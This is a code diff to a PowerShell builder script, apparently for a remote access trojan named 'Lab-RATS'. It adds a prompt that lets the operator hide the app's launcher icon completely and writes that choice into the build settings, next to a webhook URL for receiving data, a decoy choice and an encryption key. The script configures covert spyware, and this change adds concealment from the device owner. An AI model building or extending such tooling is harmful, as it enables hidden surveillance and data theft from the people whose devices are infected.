@@ -1,4 +1,4 @@
-﻿# ====================================================================
+# ====================================================================
 #                   Lab-RATS PowerShell Builder
 #                         v1.6.0 Hardened
 # ====================================================================
@@ -159,14 +159,18 @@ function Set-AppConfig {
 
     $randKey = -join ((65..90) + (97..122) + (48..57) | Get-Random -Count 16 | ForEach-Object { [char]$_ })
 
+    $hideChoice = Read-Host "    Hide launcher icon completely? (y/N)"
+    $hideLauncher = if ($hideChoice -match "^[yY]") { "true" } else { "false" }
+
     $newProps = @()
     if (Test-Path $localProps) {
         foreach ($line in Get-Content $localProps) {
-            if ($line -notlike "WEBHOOK_URL=*" -and $line -notlike "DECOY_CHOICE=*" -and $line -notlike "ENCRYPTION_KEY=*") {
+            if ($line -notlike "WEBHOOK_URL=*" -and $line -notlike "DECOY_CHOICE=*" -and $line -notlike "ENCRYPTION_KEY=*" -and $line -notlike "HIDE_LAUNCHER=*") {
                 $newProps += $line
             }
         }
     }
+    $newProps += "HIDE_LAUNCHER=$hideLauncher"
     $newProps += "WEBHOOK_URL=$webhookUrl"
     $newProps += "DECOY_CHOICE=$decoyChoice"
     $newProps += "ENCRYPTION_KEY=$randKey"
